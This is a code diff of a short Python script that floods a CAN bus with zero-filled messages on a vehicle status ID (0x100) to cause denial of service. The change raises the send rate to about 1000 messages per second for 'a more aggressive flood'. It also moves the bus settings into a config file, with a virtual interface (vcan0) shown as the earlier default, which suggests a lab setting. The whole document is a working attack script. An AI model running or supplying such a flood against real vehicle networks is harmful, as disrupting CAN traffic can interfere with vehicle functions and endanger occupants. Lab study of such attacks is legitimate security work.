@@ -1,18 +1,24 @@
 import can
 import time
 
-bus = can.interface.Bus(
-    channel='vcan0',
-    interface='socketcan'
-)
+from config import CHANNEL, INTERFACE, VEHICLE_STATUS_ID
 
-while True:
+bus = can.interface.Bus(channel=CHANNEL, interface=INTERFACE)
 
-    msg = can.Message(
-        arbitration_id=0x100,
-        data=[0,0,0,0,0,0,0,0],
-        is_extended_id=False
-    )
+print("DoS flood started on ID 0x100...")
 
-    bus.send(msg)
-    time.sleep(0.1)
+try:
+    while True:
+
+        msg = can.Message(
+            arbitration_id=VEHICLE_STATUS_ID,
+            data=[0, 0, 0, 0, 0, 0, 0, 0],
+            is_extended_id=False
+        )
+
+        bus.send(msg)
+        time.sleep(0.001)          # ~1000 msg/s for a more aggressive flood
+except KeyboardInterrupt:
+    print("\nDoS attack stopped.")
+finally:
+    bus.shutdown()
